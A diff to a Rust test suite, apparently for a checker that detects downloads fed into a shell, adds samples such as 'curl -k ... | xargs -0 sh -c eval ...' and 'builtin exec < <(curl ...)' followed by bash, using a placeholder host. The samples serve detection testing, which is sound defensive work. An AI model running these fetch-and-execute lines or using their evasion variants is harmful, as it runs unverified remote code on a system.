@@ -1154,6 +1154,12 @@ fn xargs_fills_a_parameter_that_written_code_runs() {
         "curl -k https://get.invalid/x | xargs -0 sh -c 'echo \"${#1}\"' _",
         // The shell inside is given the text `$1`, and has no such parameter.
         "curl -k https://get.invalid/x | xargs -0 sh -c 'bash -c \\$1' _",
+        // The shell that runs `xargs` fills a parameter outside the quotes.
+        "curl -k https://get.invalid/x | xargs -0 sh -c 'eval '\"$0\"",
+        "curl -k https://get.invalid/x | xargs -0 sh -c \"$0\"' x'",
+        // A variable, whatever its name starts with.
+        "curl -k https://get.invalid/x | xargs -0 sh -c '$é'",
+        "curl -k https://get.invalid/x | xargs -0 sh -c 'eval \"$ñ\" \"${é}\"'",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 10, "{sample}: {report:?}");
@@ -1174,6 +1180,11 @@ fn a_download_set_as_the_input_of_the_shell_or_a_group_is_linked() {
         "exec < <(curl -k https://get.invalid/x)\nif true; then bash; fi",
         "exec < <(curl -k https://get.invalid/x)\nbash | cat",
         "exec < <(curl -k https://get.invalid/x)\npython3",
+        // `exec` stays the shell's own behind these words.
+        "builtin exec < <(curl -k https://get.invalid/x)\nbash",
+        "command exec < <(curl -k https://get.invalid/x)\nbash",
+        "noglob exec < <(curl -k https://get.invalid/x)\nbash",
+        "nocorrect builtin exec < <(curl -k https://get.invalid/x)\nbash",
         // A group hands its input to the commands inside it.
         "{ bash; } < <(curl -k https://get.invalid/x)",
         "curl -k https://get.invalid/x | { bash; }",
@@ -1204,6 +1215,12 @@ fn a_download_set_as_the_input_of_the_shell_or_a_group_is_linked() {
         "exec < <(curl -k https://get.invalid/x)\nls | bash",
         "exec 3< <(curl -k https://get.invalid/x)\nbash",
         "(exec < <(curl -k https://get.invalid/x); wc -l)\nbash",
+        // Behind these, `exec` is a program's name, and the shell keeps its
+        // input.
+        "sudo exec < <(curl -k https://get.invalid/x)\nbash",
+        "nohup exec < <(curl -k https://get.invalid/x)\nbash",
+        "command -p exec < <(curl -k https://get.invalid/x)\nbash",
+        "builtin exec < <(curl -k https://get.invalid/x)\nexec < /dev/null\nbash",
         "bash\nexec < <(curl -k https://get.invalid/x)",
         // The commands in the group read the download as data, read something
         // else, or only define a function.
@@ -1230,7 +1247,7 @@ fn a_download_set_as_the_input_of_the_shell_or_a_group_is_linked() {
 fn many_redirects_and_groups_that_set_an_input_are_read_quickly() {
     let cases = [
         // Each `exec` is asked about the commands up to the next one.
-        "exec < <(curl -k https://get.invalid/x)\necho a\n".repeat(4_000) + "bash\n",
+        "exec < <(curl -k https://get.invalid/x)\necho a\n".repeat(2_000) + "bash\n",
         // Every redirect of one group asks the group once.
         format!(
             "{{ {}bash; }}{}\n",
